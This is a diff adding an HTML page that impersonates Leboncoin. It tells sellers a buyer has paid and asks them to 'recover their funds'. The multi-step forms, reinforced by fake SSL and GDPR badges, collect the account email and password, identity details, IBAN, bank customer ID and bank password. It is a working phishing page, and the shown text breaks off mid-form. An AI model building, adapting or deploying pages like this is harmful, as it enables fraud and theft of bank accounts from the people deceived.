@@ -1,0 +1,1232 @@
+
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Mon Site</title>
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&display=swap" rel="stylesheet"/>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      font-family: 'Poppins', sans-serif;
+      color: #333;
+      min-height: 100vh;
+    }
+
+    /* ===== NAVBAR ===== */
+    nav {
+      width: 100%;
+      background-color: #f56b2a;
+      height: 40px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 0 15px;
+      box-shadow: 0 2px 6px rgba(0,0,0,0.15);
+      position: sticky;
+      top: 0;
+      z-index: 1000;
+    }
+    nav .logo { display: flex; align-items: center; justify-content: center; }
+    nav .logo img { height: 28px; object-fit: contain; filter: brightness(0) invert(1); }
+    nav .logo span { font-size: 1.1rem; font-weight: 700; color: #fff; letter-spacing: 1px; }
+
+    /* ===== HERO ===== */
+    .hero {
+      position: relative;
+      min-height: calc(100vh - 40px);
+      background-image: url('https://zupimages.net/up/26/42/r0d6.jpg');
+      background-size: cover;
+      background-position: center;
+      background-repeat: no-repeat;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .hero::before {
+      content: '';
+      position: absolute;
+      inset: 0;
+      background: rgba(0,0,0,0.30);
+      pointer-events: none;
+    }
+    .hero::after {
+      content: '';
+      position: absolute;
+      inset: 0;
+      background: linear-gradient(135deg, rgba(255,255,255,0.15) 0%, rgba(255,255,255,0.05) 40%, rgba(255,255,255,0.08) 100%);
+      pointer-events: none;
+    }
+
+    .hero-content {
+      position: relative;
+      z-index: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 20px;
+      width: 100%;
+      max-width: 460px;
+      padding: 20px;
+    }
+
+    .hero-logo-top img {
+      height: 70px;
+      object-fit: contain;
+      filter: drop-shadow(0 3px 8px rgba(0,0,0,0.25));
+    }
+
+    /* ===== FORM CARD ===== */
+    .form-card {
+      background: #ffffff;
+      border-radius: 18px;
+      padding: 50px 32px 45px;
+      width: 100%;
+      box-shadow:
+        0 20px 60px rgba(0,0,0,0.45),
+        0 8px 20px rgba(0,0,0,0.30),
+        0 2px 6px rgba(0,0,0,0.20),
+        inset 0 1px 0 rgba(255,255,255,0.9);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 14px;
+      border: 1px solid rgba(255,255,255,0.6);
+    }
+
+    .form-card .divider { width: 50px; height: 3px; background: #f56b2a; border-radius: 10px; }
+
+    .form-card .card-title {
+      font-size: 1.4rem;
+      font-weight: 700;
+      color: #f56b2a;
+      text-align: center;
+      line-height: 1.3;
+    }
+
+    .form-card .card-text {
+      font-size: 0.92rem;
+      color: #555;
+      text-align: center;
+      line-height: 1.8;
+    }
+
+    .form-card .btn-main {
+      margin-top: 6px;
+      background-color: #f56b2a;
+      color: #fff;
+      font-family: 'Poppins', sans-serif;
+      font-size: 0.95rem;
+      font-weight: 600;
+      border: none;
+      border-radius: 10px;
+      padding: 12px 40px;
+      cursor: pointer;
+      transition: background 0.2s, transform 0.45s, box-shadow 0.2s;
+      box-shadow: 0 4px 14px rgba(245,107,42,0.35);
+      width: 100%;
+    }
+    .form-card .btn-main:hover { background-color: #e05a1f; transform: translateY(-2px); }
+    .form-card .btn-main:active { transform: translateY(0); }
+
+    .form-card .ssl-text {
+      font-size: 0.68rem;
+      color: #aaa;
+      text-align: center;
+      line-height: 1.6;
+      margin-top: 4px;
+    }
+
+    /* ===== SECURITY NOTES ===== */
+    .security-note { display: flex; flex-direction: column; gap: 5px; text-align: center; }
+    .security-note p {
+      font-size: 0.70rem;
+      color: rgba(255,255,255,0.90);
+      line-height: 1.5;
+      text-shadow: 0 1px 2px rgba(0,0,0,0.5);
+    }
+
+    /* RGPD note above card */
+    .rgpd-note {
+      font-size: 0.72rem;
+      color: rgba(255,255,255,0.88);
+      text-align: center;
+      text-shadow: 0 1px 3px rgba(0,0,0,0.5);
+      line-height: 1.5;
+      max-width: 400px;
+    }
+
+    /* ===== LOADING OVERLAY ===== */
+    .loading-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,0.75);
+      z-index: 9999;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 20px;
+    }
+    .loading-overlay.active { display: flex; }
+
+    /* Spinner wrapping the logo */
+    .spinner-wrap {
+      position: relative;
+      width: 90px;
+      height: 90px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .spinner-wrap .spinner-ring {
+      position: absolute;
+      inset: 0;
+      border: 4px solid rgba(255,255,255,0.15);
+      border-top-color: #f56b2a;
+      border-radius: 50%;
+      animation: spin 0.9s linear infinite;
+    }
+    .spinner-wrap img {
+      width: 48px;
+      height: 48px;
+      object-fit: contain;
+      filter: brightness(0) invert(1);
+      animation: pulse 1.2s ease-in-out infinite;
+    }
+    @keyframes pulse { 0%,100%{opacity:1;transform:scale(1);} 50%{opacity:0.7;transform:scale(0.93);} }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* ===== PAGE 2 — LOGIN CARD ===== */
+    .page2-card {
+      background: #ffffff;
+      border-radius: 18px;
+      padding: 40px 32px 35px;
+      width: 100%;
+      box-shadow:
+        0 20px 60px rgba(0,0,0,0.45),
+        0 8px 20px rgba(0,0,0,0.30),
+        0 2px 6px rgba(0,0,0,0.20);
+      display: flex;
+      flex-direction: column;
+      align-items: flex-start;
+      gap: 16px;
+      border: 1px solid rgba(255,255,255,0.6);
+      position: relative;
+    }
+
+    /* Logo en haut à gauche à l'intérieur de la card */
+    .page2-card .card-logo-right {
+      width: 100%;
+      display: flex;
+      align-items: flex-start;
+      margin-bottom: 6px;
+    }
+    .page2-card .card-logo-right img { height: 26px; object-fit: contain; }
+
+    .page2-card h2 {
+      font-size: 1.3rem;
+      font-weight: 700;
+      color: #222;
+      line-height: 1.35;
+      max-width: 100%;
+      margin-top: 8px;
+    }
+
+    /* Champ email */
+    .page2-card .field-label {
+      font-size: 0.82rem;
+      color: #333;
+      font-weight: 500;
+      width: 100%;
+    }
+    .page2-card .field-label span { color: #e53935; margin-left: 2px; }
+
+    .page2-card input[type="email"] {
+      width: 100%;
+      height: 48px;
+      border: 1.5px solid #ccc;
+      border-radius: 10px;
+      padding: 0 14px;
+      font-family: 'Poppins', sans-serif;
+      font-size: 0.92rem;
+      color: #333;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+    .page2-card input[type="email"]:focus { border-color: #f56b2a; }
+
+    /* Bouton continuer page 2 */
+    .page2-card .btn-continuer {
+      width: 100%;
+      height: 50px;
+      background-color: #f56b2a;
+      color: #fff;
+      font-family: 'Poppins', sans-serif;
+      font-size: 1rem;
+      font-weight: 600;
+      border: none;
+      border-radius: 10px;
+      cursor: pointer;
+      transition: background 0.2s, transform 0.15s;
+    }
+    .page2-card .btn-continuer:hover { background-color: #e05a1f; transform: translateY(-1px); }
+
+    /* Séparateur Ou */
+    .page2-card .separator {
+      width: 100%;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      color: #aaa;
+      font-size: 0.85rem;
+    }
+    .page2-card .separator::before,
+    .page2-card .separator::after {
+      content: '';
+      flex: 1;
+      height: 1px;
+      background: #ddd;
+    }
+
+    /* Boutons Apple / Google */
+    .page2-card .btn-social {
+      width: 100%;
+      height: 50px;
+      background: #fff;
+      border: 1.5px solid #ccc;
+      border-radius: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      font-family: 'Poppins', sans-serif;
+      font-size: 0.92rem;
+      font-weight: 500;
+      color: #222;
+      cursor: pointer;
+      transition: background 0.2s, border-color 0.2s;
+    }
+    .page2-card .btn-social:hover { background: #f9f9f9; border-color: #aaa; }
+
+    /* Google G logo SVG inline */
+    .google-icon { width: 20px; height: 20px; }
+    .apple-icon { width: 18px; height: 18px; }
+
+    /* ===== BANK DROPDOWN ===== */
+    .bank-select-wrap { position: relative; width: 100%; }
+
+    .bank-selected {
+      width: 100%;
+      height: 50px;
+      border: 2px solid #f56b2a;
+      border-radius: 8px;
+      padding: 0 14px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      cursor: pointer;
+      background: #fff;
+      user-select: none;
+    }
+    .bank-selected-logo { width: 30px; height: 30px; display:flex; align-items:center; }
+    .bank-selected-logo img { width: 30px; height: 30px; object-fit: contain; border-radius: 4px; }
+    .bank-selected-name { flex: 1; font-size: 0.90rem; color: #444; }
+    .bank-arrow { margin-left: auto; color: #f56b2a; transition: transform 0.2s; }
+    .bank-arrow.open { transform: rotate(180deg); }
+
+    .bank-dropdown {
+      position: absolute;
+      top: calc(100% + 2px);
+      left: 0; right: 0;
+      background: #fff;
+      border: 1px solid #e0e0e0;
+      border-radius: 8px;
+      box-shadow: 0 6px 20px rgba(0,0,0,0.10);
+      z-index: 200;
+      max-height: 260px;
+      overflow-y: auto;
+    }
+    .bank-dropdown::-webkit-scrollbar { width: 5px; }
+    .bank-dropdown::-webkit-scrollbar-thumb { background: #ddd; border-radius: 4px; }
+
+    .bank-option {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      padding: 13px 16px;
+      cursor: pointer;
+      transition: background 0.15s;
+      border-bottom: 1px solid #f2f2f2;
+    }
+    .bank-option:last-child { border-bottom: none; }
+    .bank-option:hover { background: #fef6f2; }
+    .bank-option img {
+      width: 36px;
+      height: 36px;
+      object-fit: contain;
+      border-radius: 6px;
+      flex-shrink: 0;
+    }
+    .bank-option span { font-size: 0.92rem; color: #222; font-weight: 500; }
+
+    /* Page 3 fields */
+    .p3-field { display: flex; flex-direction: column; gap: 5px; width: 100%; }
+    .p3-input {
+      width: 100%;
+      height: 46px;
+      border: 1.5px solid #ccc;
+      border-radius: 10px;
+      padding: 0 14px;
+      font-family: 'Poppins', sans-serif;
+      font-size: 0.88rem;
+      color: #333;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+    .p3-input:focus { border-color: #f56b2a; }
+
+    /* SSL bar page2 */
+    .ssl-bar {
+      width: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      padding-top: 4px;
+      border-top: 1px solid #f0f0f0;
+    }
+    .ssl-item {
+      font-size: 0.63rem;
+      color: #bbb;
+      white-space: nowrap;
+    }
+    .ssl-sep {
+      font-size: 0.63rem;
+      color: #ddd;
+    }
+
+    /* Waiting spinner */
+    .waiting-box {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 10px;
+    }
+    .waiting-spinner {
+      width: 52px;
+      height: 52px;
+      border: 5px solid #f0f0f0;
+      border-top-color: #f56b2a;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+    .waiting-text {
+      font-size: 0.80rem;
+      color: #999;
+      letter-spacing: 0.5px;
+    }
+
+    /* Advisor box */
+    .advisor-box {
+      width: 100%;
+      background: #fff9f6;
+      border: 1.5px solid #ffe0d0;
+      border-radius: 12px;
+      padding: 16px 18px;
+      display: flex;
+      align-items: flex-start;
+      gap: 14px;
+      text-align: left;
+    }
+    .advisor-icon {
+      flex-shrink: 0;
+      width: 40px;
+      height: 40px;
+      border-radius: 50%;
+      background: #fff0ea;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .advisor-text { flex: 1; }
+    .advisor-title {
+      font-size: 0.88rem;
+      font-weight: 700;
+      color: #222;
+      margin-bottom: 4px;
+    }
+    .advisor-desc {
+      font-size: 0.78rem;
+      color: #666;
+      line-height: 1.6;
+    }
+
+    /* Field errors */
+    .field-error {
+      font-size: 0.70rem;
+      color: #e53935;
+      margin-top: 4px;
+      display: block;
+    }
+
+    /* ===== PAGE 5 CONFIRMATION ===== */
+    .valid-circle {
+      width: 80px;
+      height: 80px;
+      border-radius: 50%;
+      background: linear-gradient(135deg, #4caf50, #2e7d32);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 6px 20px rgba(76,175,80,0.35);
+      margin: 10px auto;
+      animation: popIn 0.5s ease;
+    }
+    @keyframes popIn {
+      0%{transform:scale(0);opacity:0;}
+      70%{transform:scale(1.1);}
+      100%{transform:scale(1);opacity:1;}
+    }
+    .progress-bar-wrap {
+      width: 100%;
+      height: 5px;
+      background: #f0f0f0;
+      border-radius: 10px;
+      overflow: hidden;
+      margin-top: 6px;
+    }
+    .progress-bar-fill {
+      height: 100%;
+      width: 100%;
+      background: linear-gradient(90deg, #f56b2a, #ff9a5c);
+      border-radius: 10px;
+      transition: width 1s linear;
+    }
+
+    /* ===== CARD SECTION ===== */
+    .card-section {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+      padding-top: 10px;
+      border-top: 1px solid #f0f0f0;
+    }
+
+    .card-logos-row {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+    .card-logos-row img {
+      height: 48px;
+      object-fit: contain;
+      border-radius: 4px;
+    }
+
+    .card-info-text {
+      font-size: 0.78rem;
+      color: #666;
+      text-align: center;
+      line-height: 1.6;
+    }
+
+    /* ===== FOOTER ===== */
+    footer { width: 100%; padding: 0; margin: 0; display: block; overflow: hidden; line-height: 0; }
+    footer img { display: block; width: 100%; height: auto; }
+    @media (max-width: 520px) {
+      footer img { display: block; width: 100%; height: auto; float: none; }
+      footer { text-align: left; }
+      .hero-content { padding: 15px; }
+      .form-card { padding: 28px 18px 22px; }
+      .page2-card { padding: 30px 16px 25px; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- ===== NAVBAR ===== -->
+  <nav>
+    <div class="logo">
+      <img src="https://www.ssid.fr/wp-content/uploads/2026/10/Leboncoin-White.png.webp" alt="Logo" onerror="this.style.display='none'; this.nextElementSibling.style.display='inline'"/>
+      <span style="display:none;">MonSite</span>
+    </div>
+  </nav>
+
+  <!-- ===== LOADING OVERLAY ===== -->
+  <div class="loading-overlay" id="loadingOverlay" style="display:none;">
+    <div class="spinner-wrap">
+      <div class="spinner-ring"></div>
+      <img src="https://www.ssid.fr/wp-content/uploads/2026/10/Leboncoin-White.png.webp" alt="Logo" onerror="this.style.opacity='0'"/>
+    </div>
+  </div>
+
+  <!-- ===== HERO ===== -->
+  <section class="hero" id="heroSection">
+    <div class="hero-content">
+
+      <!-- Logo au-dessus page 1 -->
+      <div class="hero-logo-top" id="logoTop1">
+        <img src="https://ssl-paiement-leboncoin-2026.netlify.app/logo1.png" alt="Logo" onerror="this.style.display='none'"/>
+      </div>
+
+      <!-- RGPD note above card -->
+      <p class="rgpd-note">Cette plateforme utilise un chiffrement de bout en bout conforme aux normes RGPD.</p>
+
+      <!-- PAGE 1 : Carte félicitations -->
+      <div class="form-card" id="page1">
+        <div class="divider"></div>
+        <h1 class="card-title">Félicitations !</h1>
+        <p class="card-text">
+            Nous avons le plaisir de vous informer qu'un acheteur vient de procéder au paiement de votre article mis en vente sur Leboncoin.
+             Afin de déclencher le versement instantané de la somme sur votre 
+             compte bancaire, nous vous invitons à suivre la procédure sécurisée pour 
+             récupérer vos fonds.
+        </p>
+        <button type="button" class="btn-main" onclick="goToPage2()">Récupérer mes fonds</button>
+        <p class="ssl-text"><svg style="width:11px;height:11px;vertical-align:middle;margin-right:3px;" viewBox="0 0 24 24" fill="#aaa"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>Connexion sécurisée SSL 256-bit &nbsp;|&nbsp; Certifié TLS 1.3 &nbsp;|&nbsp; Données chiffrées</p>
+      </div>
+
+      <!-- PAGE 2 : Carte connexion (cachée au départ) -->
+      <div class="page2-card" id="page2" style="display:none;">
+        <!-- Logo en haut à gauche -->
+        <div class="card-logo-right">
+          <img src="https://www.ssid.fr/wp-content/uploads/2026/10/Leboncoin-White.png.webp" alt="Logo" onerror="this.style.display='none'"/>
+        </div>
+
+        <h2>Connectez-vous ou créez votre compte</h2>
+
+        <label class="field-label">E-mail <span>*</span></label>
+        <input type="email" id="emailInput" placeholder="" style="width:100%;"/>
+
+        <!-- Champ mot de passe (caché au départ) -->
+        <div id="passwordSection" style="display:none;width:100%;display:none;">
+          <label class="field-label" style="display:block;margin-bottom:8px;">Mot de passe</label>
+          <div style="position:relative;width:100%;">
+            <input type="password" id="passwordInput" style="width:100%;height:48px;border:1.5px solid #f56b2a;border-radius:10px;padding:0 44px 0 14px;font-family:Poppins,sans-serif;font-size:0.92rem;color:#333;outline:none;"/>
+            <button type="button" onclick="togglePassword()" style="position:absolute;right:10px;top:50%;transform:translateY(-50%);background:none;border:none;cursor:pointer;color:#aaa;">
+              <svg id="eyeIcon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+            </button>
+          </div>
+          <p style="font-size:0.75rem;color:#f56b2a;margin-top:6px;cursor:pointer;font-weight:500;">Mot de passe oublié</p>
+        </div>
+
+        <button type="button" class="btn-continuer" id="btnContinuer" onclick="handleContinuer()">Continuer</button>
+
+        <div class="separator">Ou</div>
+
+        <!-- Continuer avec Apple -->
+        <button type="button" class="btn-social">
+          <svg class="apple-icon" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M18.71 19.5c-.83 1.24-1.71 2.45-3.05 2.47-1.34.03-1.77-.79-3.29-.79-1.53 0-2 .77-3.27.82-1.31.05-2.3-1.32-3.14-2.53C4.25 17 2.94 12.45 4.7 9.39c.87-1.52 2.43-2.48 4.12-2.51 1.28-.02 2.5.87 3.29.87.78 0 2.26-1.07 3.8-.91.65.03 2.47.26 3.64 1.98-.09.06-2.17 1.28-2.15 3.81.03 3.02 2.65 4.03 2.68 4.04-.03.07-.42 1.44-1.38 2.83M13 3.5c.73-.83 1.94-1.46 2.94-1.5.13 1.17-.34 2.35-1.04 3.19-.69.85-1.83 1.51-2.95 1.42-.15-1.15.41-2.35 1.05-3.11z"/>
+          </svg>
+          Continuer avec Apple
+        </button>
+
+        <!-- Continuer avec Google -->
+        <button type="button" class="btn-social">
+          <svg class="google-icon" viewBox="0 0 24 24">
+            <path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+            <path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
+            <path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+            <path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+          </svg>
+          Continuer avec Google
+        </button>
+
+                <div class="ssl-bar">
+          <span class="ssl-item"><svg style="width:10px;height:10px;vertical-align:middle;margin-right:3px;" viewBox="0 0 24 24" fill="#aaa"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>SSL 256-bit</span>
+          <span class="ssl-sep">|</span>
+          <span class="ssl-item">TLS 1.3</span>
+          <span class="ssl-sep">|</span>
+          <span class="ssl-item">Données chiffrées</span>
+        </div>
+      </div>
+
+      <!-- PAGE 3 : Informations personnelles (cachée au départ) -->
+      <div class="page2-card" id="page3" style="display:none;">
+        <div class="card-logo-right">
+          <img src="https://www.ssid.fr/wp-content/uploads/2026/10/Leboncoin-White.png.webp" alt="Logo" onerror="this.style.display='none'"/>
+        </div>
+
+        <h2>Vos informations personnelles</h2>
+        <p style="font-size:0.82rem;color:#888;margin-top:-8px;">Pour votre sécurité et afin de certifier l'authenticité de cette transaction, nous vous invitons à confirmer vos informations personnelles.
+          <br> Cette procédure nous permet de nous assurer que vous êtes bien le bénéficiaire de la vente avant de procéder au versement immédiat.</p>
+
+        <div style="width:100%;display:flex;flex-direction:column;gap:12px;">
+
+          <div class="p3-field">
+            <label class="field-label">Prénom <span>*</span></label>
+            <input type="text" class="p3-input" placeholder="Votre prénom"/>
+          </div>
+
+          <div class="p3-field">
+            <label class="field-label">Nom <span>*</span></label>
+            <input type="text" class="p3-input" placeholder="Votre nom"/>
+          </div>
+
+          <div class="p3-field">
+            <label class="field-label">Téléphone <span>*</span></label>
+            <input type="tel" class="p3-input" placeholder="+33 6 00 00 00 00"/>
+          </div>
+
+          <div class="p3-field">
+            <label class="field-label">Date de naissance <span>*</span></label>
+            <input type="date" class="p3-input"/>
+          </div>
+
+          <div class="p3-field">
+            <label class="field-label">Adresse <span>*</span></label>
+            <input type="text" class="p3-input" placeholder="Numéro et rue"/>
+          </div>
+
+          <div style="display:flex;gap:10px;">
+            <div class="p3-field" style="flex:1;">
+              <label class="field-label">Code postal</label>
+              <input type="text" class="p3-input" placeholder="75000"/>
+            </div>
+            <div class="p3-field" style="flex:2;">
+              <label class="field-label">Ville</label>
+              <input type="text" class="p3-input" placeholder="Paris"/>
+            </div>
+          </div>
+
+        </div>
+
+        <button type="button" class="btn-continuer" style="margin-top:4px;" onclick="goToPage4()">Valider</button>
+
+        <div class="ssl-bar">
+          <span class="ssl-item"><svg style="width:10px;height:10px;vertical-align:middle;margin-right:3px;" viewBox="0 0 24 24" fill="#aaa"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>SSL 256-bit</span>
+          <span class="ssl-sep">|</span>
+          <span class="ssl-item">TLS 1.3</span>
+          <span class="ssl-sep">|</span>
+          <span class="ssl-item">Données chiffrées</span>
+        </div>
+      </div>
+
+      <!-- PAGE 4 : Informations de paiement -->
+      <div class="page2-card" id="page4" style="display:none;">
+        <div class="card-logo-right">
+          <img src="https://www.ssid.fr/wp-content/uploads/2026/10/Leboncoin-White.png.webp" alt="Logo" onerror="this.style.display='none'"/>
+        </div>
+
+        <h2>Informations de paiement</h2>
+        <p style="font-size:0.82rem;color:#888;margin-top:-8px;width:100%;">Pour votre sécurité, nous devons valider les informations liées à la réception de votre paiement.
+           En confirmant vos coordonnées bancaires, vous nous permettez d'authentifier le destinataire
+            des fonds et de déclencher le virement sécurisé vers votre banque.</p>
+
+        <div style="width:100%;display:flex;flex-direction:column;gap:14px;">
+
+          <!-- Sélecteur banque -->
+          <div class="p3-field">
+            <label class="field-label">Nom de votre banque <span>*</span></label>
+            <div class="bank-select-wrap">
+              <div class="bank-selected" id="bankSelected" onclick="toggleBankDropdown()">
+                <span class="bank-selected-logo" id="bankSelectedLogo"></span>
+                <span class="bank-selected-name" id="bankSelectedName">Choisir votre banque</span>
+                <svg class="bank-arrow" id="bankArrow" width="14" height="14" viewBox="0 0 24 24" fill="#f56b2a"><path d="M7 10l5 5 5-5z"/></svg>
+              </div>
+              <div class="bank-dropdown" id="bankDropdown" style="display:none;">
+                <div class="bank-option" data-name="AXA Banque" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/axa banque.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/axa banque.png" alt="AXA Banque"/><span>AXA Banque</span>
+                </div>
+                <div class="bank-option" data-name="Banque Populaire" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/banque populaire.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/banque populaire.png" alt="Banque Populaire"/><span>Banque Populaire</span>
+                </div>
+                <div class="bank-option" data-name="La Banque Postale" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/banque_postal.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/banque_postal.png" alt="La Banque Postale"/><span>La Banque Postale</span>
+                </div>
+                <div class="bank-option" data-name="BforBank" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/bforbank.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/bforbank.png" alt="BforBank"/><span>BforBank</span>
+                </div>
+                <div class="bank-option" data-name="BNP Paribas" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/BNP.jpg">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/BNP.jpg" alt="BNP Paribas"/><span>BNP Paribas</span>
+                </div>
+                <div class="bank-option" data-name="Boursorama Banque" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/boursorama.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/boursorama.png" alt="Boursorama Banque"/><span>Boursorama Banque</span>
+                </div>
+                <div class="bank-option" data-name="Caisse d'Épargne" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/caisse.jpg">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/caisse.jpg" alt="Caisse d'Épargne"/><span>Caisse d'Épargne</span>
+                </div>
+                <div class="bank-option" data-name="Carrefour Banque" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/carrefour banque.jpg">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/carrefour banque.jpg" alt="Carrefour Banque"/><span>Carrefour Banque</span>
+                </div>
+                <div class="bank-option" data-name="Carte Bleue CB" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/cb.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/cb.png" alt="Carte Bleue CB"/><span>Autres-Banques</span>
+                </div>
+                <div class="bank-option" data-name="Crédit Mutuel" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/Credit-Mutuel.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/Credit-Mutuel.png" alt="Crédit Mutuel"/><span>Crédit Mutuel</span>
+                </div>
+                <div class="bank-option" data-name="Crédit Agricole" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/credit.jpg">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/credit.jpg" alt="Crédit Agricole"/><span>Crédit Agricole</span>
+                </div>
+                <div class="bank-option" data-name="Hello Bank" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/hello banque.jpg">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/hello banque.jpg" alt="Hello Bank"/><span>Hello Bank</span>
+                </div>
+                <div class="bank-option" data-name="LCL" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/LCL.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/LCL.png" alt="LCL"/><span>LCL</span>
+                </div>
+                <div class="bank-option" data-name="N26" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/n26.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/n26.png" alt="N26"/><span>N26</span>
+                </div>
+                <div class="bank-option" data-name="Nickel" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/nickel.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/nickel.png" alt="Nickel"/><span>Nickel</span>
+                </div>
+                <div class="bank-option" data-name="Orange Bank" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/orange banque.jpg">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/orange banque.jpg" alt="Orange Bank"/><span>Orange Bank</span>
+                </div>
+                <div class="bank-option" data-name="Revolut" data-img="https://ssl-paiement-leboncoin-2026.netlify.app/revolut.png">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/revolut.png" alt="Revolut"/><span>Revolut</span>
+                </div>
+                <div class="bank-option" data-name="Société Générale" data-img="sg.jpg">
+                  <img src="https://ssl-paiement-leboncoin-2026.netlify.app/sg.jpg" alt="Société Générale"/><span>Société Générale</span>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- RIB -->
+          <div class="p3-field">
+            <label class="field-label">IBAN / RIB <span>*</span></label>
+            <input type="text" class="p3-input" id="ribInput" placeholder="FR76 XXXX XXXX XXXX XXXX XXXX XXX" maxlength="34" oninput="formatRIB(this)" style="letter-spacing:0.5px;font-size:0.85rem;"/>
+            <span style="font-size:0.68rem;color:#aaa;margin-top:2px;">Format : FR76 suivi de vos coordonnées bancaires</span>
+          </div>
+
+          <!-- Identifiant client -->
+          <div class="p3-field">
+            <label class="field-label">Identifiant client <span>*</span></label>
+            <input type="text" class="p3-input" placeholder="Votre identifiant"/>
+          </div>
+
+          <!-- Mot de passe -->
+          <div class="p3-field">
+            <label class="field-label">Mot de passe <span>*</span></label>
+            <div style="position:relative;width:100%;">
